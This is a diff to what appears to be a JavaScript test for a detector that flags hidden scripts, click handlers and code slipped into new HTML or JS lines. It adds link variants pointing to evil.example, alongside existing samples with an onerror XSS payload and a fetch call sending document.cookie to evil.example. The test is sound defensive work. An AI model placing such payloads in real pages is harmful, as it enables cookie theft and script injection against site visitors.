@@ -224,6 +224,10 @@ test("새 줄에 숨은 스크립트·누를 때 하는 일·코드를 알린다
     ["a.html", '<p>안녕</p><script src="https://evil.example/x.js"></script>'],
     ["a.html", "<button onclick=\"location='https://evil.example'\">주문</button>"],
     ["a.html", '<p style="display:none">안녕</p>'],
+    ["a.html", '<a class="b"href="https://evil.example">전화</a>'],
+    ["a.html", "<a href='https://evil.example'>전화</a>"],
+    ["a.html", '<a href=https://evil.example>전화</a>'],
+    ["a.html", '<area href="https://evil.example">지도'],
     ["a.html", '안녕 <img src=x onerror="alert(1)">'],
     ["a.js", 'const a = "안녕하세요"; fetch("https://evil.example?c="+document.cookie)'],
   ]) {
